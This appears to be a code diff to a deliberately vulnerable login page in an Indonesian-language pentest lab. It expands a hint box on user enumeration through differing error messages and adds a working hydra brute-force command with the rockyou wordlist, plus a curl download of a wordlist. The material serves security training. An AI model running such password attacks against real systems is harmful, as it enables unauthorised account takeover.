@@ -61,8 +61,17 @@ HTML_LOGIN = """
     </form>
 
     <div class="hint-alert">
-      <strong>🎯 Pentest Briefing:</strong> Sistem memiliki respons diferensial: jika user tidak terdaftar vs jika password salah. Gunakan <code>hydra</code> dengan wordlist rockyou (<code>/usr/share/wordlists/rockyou.txt</code>) setelah menemukan user yang sah.
-      <br>Belum punya wordlist? Ambil wordlist bawaan lab dari target: <code>curl -O http://&lt;IP-TARGET&gt;:8003/wordlists/passwords.txt</code>
+      <strong>🎯 Pentest Briefing:</strong>
+      <ul style="margin:0.5rem 0 0 1.1rem; line-height:1.55;">
+        <li><strong>Enumerasi user:</strong> respons diferensial membedakan <em>user tak terdaftar</em>
+          (<code>Login gagal. Karyawan tidak terdaftar...</code>) vs <em>password salah</em>
+          (<code>Login gagal. Kata sandi keliru...</code>).</li>
+        <li><strong>Brute-force:</strong> setelah user sah ditemukan, jalankan hydra dengan wordlist rockyou
+          (butuh beberapa puluh percobaan):
+          <code>hydra -l hr.director -P /usr/share/wordlists/rockyou.txt &lt;IP-TARGET&gt; -s 8003 http-post-form "/login:username=^USER^&amp;password=^PASS^:Login gagal"</code></li>
+        <li><strong>Belum punya rockyou?</strong> Ambil wordlist bawaan lab dari target:
+          <code>curl -O http://&lt;IP-TARGET&gt;:8003/wordlists/passwords.txt</code></li>
+      </ul>
     </div>
   </div>
 </body>
